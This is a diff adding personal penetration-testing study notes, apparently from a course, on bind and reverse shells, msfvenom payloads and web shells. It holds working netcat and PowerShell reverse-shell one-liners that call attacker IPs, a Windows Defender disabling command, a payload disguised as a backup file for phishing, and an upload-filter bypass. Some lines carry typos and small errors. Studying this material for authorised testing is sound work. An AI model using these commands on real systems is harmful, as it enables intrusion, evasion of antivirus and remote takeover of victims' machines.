@@ -1,0 +1,316 @@
+Every operating system has a shell, nad to interact with it, we must use a terminal emulator. there are some common ones:
+
+Windows Terminal	Windows
+cmder			Windwows
+PuTTY			Windows
+kitty			Windows, linux, macOS
+alacritty		Windows, Linux, MacOS
+xterm			Linux
+GNOME Terminal		Linux
+MATE Terminal		Linux
+Konsole			Linux
+Terminal		MacOS
+iTerm2			MacOS
+
+Command Language Interpreters
+
+this translates the commands we run into actionable instructions for the machine to follow. These are made up of shell scripting languages, Command and Scripting Interpreters, as defined in the Execution techniques of the MITRE ATT&CK Matrix.
+
+we can check the type of shell we are using with the env command in our CLI (In this case, command line interface)
+
+
+BIND SHELLS
+a bind shell works the opposite way from a reverse shell, where the target will listen and wait for a connetion from the attackers system
+
+bind shells arent typically the ideal shell to try to go for on a target system, as an anttackers connection will typically be blocked, we will probably need a complex way to start a listeneer on the target machine, we would most likely need to be on the same network as the target.
+
+on the target machine, we can start a netcat listener with:
+
+nc -lvnp <port>
+this will listen on the defined port on all interfaces (eth0, wlan0, etc.)
+
+to connect, on our attacking machine, we would need to:
+nc -nv <target_ip> <port>
+
+this will start a tcp connection between the two machines, but this is not an interactive shell. This essentially functions like a messaging system.
+
+now, on the target system, we will need to establish a pipe to send what we give to the target system to a shell interpreter. we do this by specifying the directory, shell, and listener.
+
+(on the server) here's a simple one liner to establish this setup (assuming all variables are present on the system)
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc -l <attacker_ip> <port> > /tmp/f
+
+now, connecting to our target should show us an interactive shell
+
+
+REVERSE SHELLS
+a reverse shell works (the OBJECTIVELY CORRECT WAY) by having the target connect back to us, instead of the other way around.
+
+we can find all kinds of shell payloads on revshell generator. This means we have a massive list of different shells for many services, and also bind and reverse shells
+
+if we can run a shell on our targets CLI (on windows), chances are that windows AV will block it.  So, we run:
+Set-MpPreference -DisableRealtimeMonitoring $true
+
+
+INTRO TO PAYLOADS
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc 10.10.14.12 7777 > /tmp/f
+this is a one line payload that will start the target machine to listen for a connection from us (preferably). lets break it into its component parts:
+
+rm -f /tmp/f;
+removes the /tmp/f file if it exists. the ; is used to execute the command sequentially
+
+mkfifo /tmp/f;
+Makes a FIFO named pipe file at the location specified. in this case, /tmp/f is the FIFO named pipe, the semi-colon ; is used as before, to execute the command sequentially
+
+cat /tmp/f |
+Concatenates the FIFO named pipe file /tmp/f, the pipe connects the standard output of cat /tmp/f to the standard nput of the command that comes after the pipe (|)
+
+/bin/bash -i 2>&1 |
+Specifies the command language interpreter using the -i option to make sure the shell is interactive.  2&>1 ensures the standard error data stream(2) & standard output data stream (1) are redirected to the command following the next pipe
+
+nc 10.10.14.12 > /tmp/f
+This opens the connection, and with all the previous steps of the command, we now have an interactive shell.
+
+
+POWERSHELL ONE LINER EXPLAINED
+powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('10.10.14.158',443);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+
+powershell -nop -c
+executes powersell with no profile (nop) and executes the command/script block (-c) contained in the quotes (the rest of the command). this command is issued in command prompt, which is why we call powershell at the start.
+
+"$client = New-Object System.Net.Sockets.TCPClient(10.10.14.158, 443);
+sets the variable $client equal to the New-Object cmdlet, which creates an instance of the System.Net.Sockets.TCPClient .NET framework object. the .NET framework object will connect with the TCP socket listed in the parentheses (10.10.14.158, 443). the ; once again ensures code and commands are executed sequentially.
+
+$stream = $client.GetStream();
+sets the $stream variable equal to the $client variable and the .NET framework method GetStream (this facilitates network communications)
+
+[byte[]]$bytes = 0..65535|%{0};
+Creates a byte type array ([]) called $bytes that returns 65,535 zeros as the values in the array. This is essentially an empty byte stream that will be directed to the TCP Listener on an attack box awaiting a connection
+
+while((4i = $stream.Read($bytes, 0, $bytes.length)) -ne 0)
+this starts a while loop containing the $i variable set equal to the .NET framework Stream.Read method. The parameters: buffer($bytes), offset(0), and count ($bytes.length) are defined inside the parenthesis of this method
+
+{;$data = (New-Object -TypeName System.Text.ASCIIEndoing).GetString($bytes, 0, $i);
+Sets the $data variable to an ASCII encoding .NET framework class that will be used in conjunction with the GetString method to encode the byte stream ($bytes) into ASCII. In short, what we type won't just be transmitted and received as empty bits but will be encoded as ASCII text
+
+$sendback = (iex $data 2>&1 | Out-String );
+Sets the variable $sendback equal to the Invoke-Expression (iex) cmdlet against the $data variable, then redirects both the standard error and standard output through a pipe to the Out-String cmdlet which converts input objects into strings. Because Invoke-Expression is used, everything stored in $data will be run on the local computer. i bet ; means the same as always
+
+$sendback2 = $sendback + 'PS' + (pwd).path + '> ';
+sets the variable $sendback2 equal to the $sendback variable plus 'PS' plus the current working directory plus '> '. This is what gives the shell the iconic look, like: PS C:\system32> 
+
+$sendbyte= ([text.encoding]::ASCII).GetBytes($sendback2);
+$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()}
+sets the variable $sendbyte to the ASCII encoded byte stream that wil use a TCP client to initiate a PowerShell session with a netcat listener on the attack box.
+
+$client.Close()"
+this is what will be used to close the connection when it is terminated. 
+<--------------------------------------------FIND IF OMITTING WOULD KEEP CONN OPEN------------------------>
+
+
+
+CRAFTING PAYLOADS WITH MSFVENOM
+
+we can use msfvenom to craft a payload and send it via email or other means of social engineering to drivethe user to execute the file. we can also encrypt and encode payloads to bypass anti virus detection signatures
+
+to see msfvenom payloads, we can run:
+
+msfvenom -l payloads
+
+
+Staged vs Stageless payloads
+a staged payload works in chunks. The output executeable will simply send a request back to us for the rest of the payload. the obvious boons of this are a smaller file, so a smaller signature, however, the flaw is that our retrieval request for the rest of the payload may be blocked by the targets firewall, and if it is, we will never know. This means we will need a pretty good idea of the network and firewall configuration for this payload type to be useful to us. (yes, we can send requests over channels we know are open, like https or ftp, but its still risky to do it blind)
+
+a stageless payload is exactly as it sounds. This is where the output executeable is the entirety of the payload. As aforementioned, this creates a bigger and more detectable signature, but we have the generous upside of only having two points of failiure (the chance that the program is even executed by a user, and if the payload functions as intended). these are also better in situations where we may be operating with a high latency/unstable network. Additionally, their signature is somewhat reduced as they send less requests
+
+now, lets break down creating a stageless payload, using the shell_reverse_tcp payload from msfvenom:
+
+msfvenom -p linux/x64/shell_reverse_tcp LHOST = <attacker_ip> LPORT=<port> -f elf > createbackup.elf
+
+msfvenom 	calls msfvenom
+-p		flag for the payload argument
+LHOST/LPORT	arguments for the payload (described in the options for the payload)
+-f		format (exe, elf, bat, etc)
+>		output file specification
+
+we now have our payload, and we can deliver it however we please.
+we must start a netcat listener on our local machine in order to catch the incoming shell connection following execution
+
+
+
+INFILTRATING WINDOWS
+first off, fingerprinting
+windows will respond with an ICMP TTL of 32 or 128
+we can also use the -O flag with nmap
+we can also use the NSE script banner.nse (set using --script banner.nse)
+
+for our purposes, we need to know a few native windows filetypes that we can use for our payloads:
+DLLs - Dynamic linked libraries. intended for code that can be used by multiple programs. For our purposes, we can inject to a vulnerable library on the host machine and elevate our privileges to SYSTEM or bypass User Account Controls
+Batch - These are text based DOS scripts used by sysadmins to complete multiple tasks through the CLI. For our purposes, we can use these to open a port on the target machine or connect back to us. we can then perform basic enueration and feed us info back over the open port.
+VBS - VBscript is a lightweight scripting language based on microsofts visual basic. it is dated, but still useful to us for phishing, or abusing macros in word, excel, or other windows native types of documents.
+MSI - the installaton database for the windows installer. this instructs a machine on how to install dependencies when installing a new program. we can craft a payload as a .msi file. Once we have it on the host, we can use msiexec to execute our file, which gives us further access, such as an elevated reverse shell.
+PowerShell - This is a shell environment and scripting language. This can provide us with a plethora of options when it comes to gaining a shell and execution on a host, among many other steps in our penetration testing process.
+
+
+Tools, Tactics, and Procedures for payload generation, transfer and execution
+
+Payload Generation
+we have plenty tools that will work for generating payloads.
+
+MSFVenom & Metasploit framework
+Payload All The Things
+Mythic C2 Framework
+Nishang
+Darkarmour
+
+Transfer and execution
+Impacket - This is a toolkit that gives us a way to interact with network protocols directly. Some of the most exciting tools in this collection are psexec, smbclient, wmi, kerberos, and the ability to start an SMB server.
+Payload All The Things - great resource to find quick oneliners to help transfer files across hosts expidently(practical, useful, convenient)
+SMB - a great protocol for transferring files between hosts. we can use these SMB file shares along with C$ and admin$ to host and transfer our payload and exfitrate data over the links
+Remote execution via MSF - many exploit modules in MSF will build, stage, and execute payloads automatically.
+Other protocols - we can use FTP, TFTP, HTTP/S and more to upload files.
+
+when on a machine, there will be cmd and powershell available to us. the best use cases for the shell languages are as follows:
+
+CMD
+when you are on an older host that doesnt include powershell
+When you only require simple interactions/access to the host
+When you plan to use batch files, net commands, or MS-DOS native tools
+When you believe execution policies may affect your ability to run scripts or other actions on the host
+
+PowerShell
+When you are planning to utilise cmdlets or other custom built scripts
+When you wish to interact with .NET objects instead of text output
+When being stealthy is of lesser concern
+If you are planning to interact with cloud-based services and hosts
+if your scripts set and use aliases
+
+WSL and PowerShell for Linux
+Due to rapidly evolving norms in tech, there are tools that bridge the gap and get the best of both worlds for windows and linux. This can bite people in the behinds though, as actions taken on the Windows Subsystem for linux dont get parsed by windows defender, making it a blind spot.
+
+The same ssues are present on PowerShell Core (windows on linux)
+
+
+
+INFILTRATING UNIX/LINUX
+
+when considering how we will establish a shell on a linux system, we need to consider:
+
+What distribution of linux is the target running
+What shell & programming languages are on the target system
+What function is the system serving for the network its on
+What application is the system hosting
+Are there any known vulnerabilities
+
+we can add our own exploits to metasploit. do:
+locate exploits
+then just paste our exploits into the directory
+
+
+if we drop into a shell and have no system prompt for the shell, this is a non-tty shell. to stabilise this, if python is present, we can use this one liner:
+python -c 'import pty; pty.spawn("/bin/sh")'
+
+
+SPAWNING INTERACTIVE SHELLS
+
+when spawning an interactive shell, we can simplt find the shell interpreter language's root directory (/bin/sh, /bin/bash), then -i
+
+for example, for sh (bourne shell):
+/bin/sh -i		Spawns an interactive shell
+
+
+Perl
+
+perl -e 'exec "/bin/sh";'		works with the path to any shell interpreters language dir
+perl: exec "/bin/sh";			works with the path to any shell interpreters language dir
+
+
+Ruby
+
+ruby: exec "/bin/sh"			works with the path to any shell interpreters language dir
+
+
+Lua
+
+lua: os.execute('/bin/sh')		works with the path to any shell interpreters language dir
+
+
+AWK
+
+awk 'BEGIN {system("/bin/sh")}'		works with the path to any shell interpreters language dir
+
+
+Find
+
+find / -name <nameoffile> -exec /bin/awk 'BEGIN {system("/bin/sh")}'\;	works with the path to any shell interpreters language dir
+This uses the find command to send the contents of a file we find (a script we wrote) to the shell language interpreter. this works with any of the languages covered
+
+
+Exec
+find . -exec /bin/sh \; -quit		works with the path to any shell interpreters language dir
+
+
+Vim
+vim -c ':!/bin/sh'			works with the path to any shell interpreters language dir
+
+vim
+:set shell=/bin/sh			works with the path to any shell interpreters language dir
+:shell
+
+
+
+despite being able to spawn a shell, this shell will likely not operate with high level privileges. to check privileges on the item we are using to spawn the shell, use ls -la <itemname>. if this reveals that the item is owned by a user, or even root, we will have a shell with the same level of privileges as that user.
+
+
+we can also check what sudo permissions our shell has with sudo -l
+
+
+WEB SHELLS
+Web shells are like shells, but we upload them to a web server and get them to execute code, or use them as an interactive shell (p0wnyshell) and use thrm through our web browser.
+
+a webshell that is widely used is laudanum.
+we can find laudanum at /usr/share/laudanum, where we can find different directories denoting the different file types laudanum covers.
+when we want to use them we will copy them with:
+cp /usr/share/laudanum/type/shell.type /tmp/webshellbase/shell.type
+we can add our IP to the list on line 50 to get it to accept connections from us
+
+
+another good learning resource is ippsec.rocks
+
+
+Antak webshell is another widely used webshell (/usr/share/nishang/Antak-WebShell/antak.aspx)
+we need to add a username and password at line 14 to use it
+
+
+PHP WEB SHELLS
+since PHP processes code and commands server side, we can use pre written payloads to gain a shell through the browser or initiate a reverse shell session with our attacking machine.
+
+if we want to upload our php webshell (Hackthebox uses WhiteWinterWolf's PHP shell, I will be using p0wnyshell), bypassing restrictions to only upload images, we can use burp suite.
+
+
+in the post section of the request, we can change the content-type section from application/x-php to image/gif
+
+
+DETECTION & PREVENTION
+
+common ways that attackers are found on compromised machines are:
+File uploads
+Suspicious user interactions (regular users running scripts, whoami being issued on a machine that's been used for ages by one employee, etc)
+failing to abide by expected traffic from a machine
+if the target network has a security appliance capable of deep packet inspection
+watching traffic on suspicious ports.
+to prevent hacks, we can:
+sandbox applications
+implement a least privilege permission policy
+segment hosts
+implement physical and application layer firewalls
+
+
+
+
+
+
+
+
+
+
+
